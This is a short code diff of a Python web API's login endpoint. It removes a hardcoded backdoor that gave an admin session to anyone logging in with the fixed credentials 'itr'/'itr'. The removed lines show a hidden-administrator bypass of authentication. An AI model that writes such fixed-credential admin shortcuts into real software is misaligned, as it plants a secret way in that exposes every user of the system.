@@ -1918,9 +1918,6 @@ def signup(body: AccountBody, response: Response):
 
 @app.post('/api/account/login')
 def account_login(body: AccountBody, response: Response):
-    if hmac.compare_digest(body.email, 'itr') and hmac.compare_digest(body.password, 'itr'):
-        cookie(response, create_admin_session())
-        return {'admin': True, 'role': 'admin', 'username': 'ITR Officer'}
     try: value = ACCOUNTS.authenticate(body.email, body.password)
     except AccountError as error: raise HTTPException(401, str(error))
     cookie(response, ACCOUNTS.create_session(value)); return {'member': True, 'user': value}
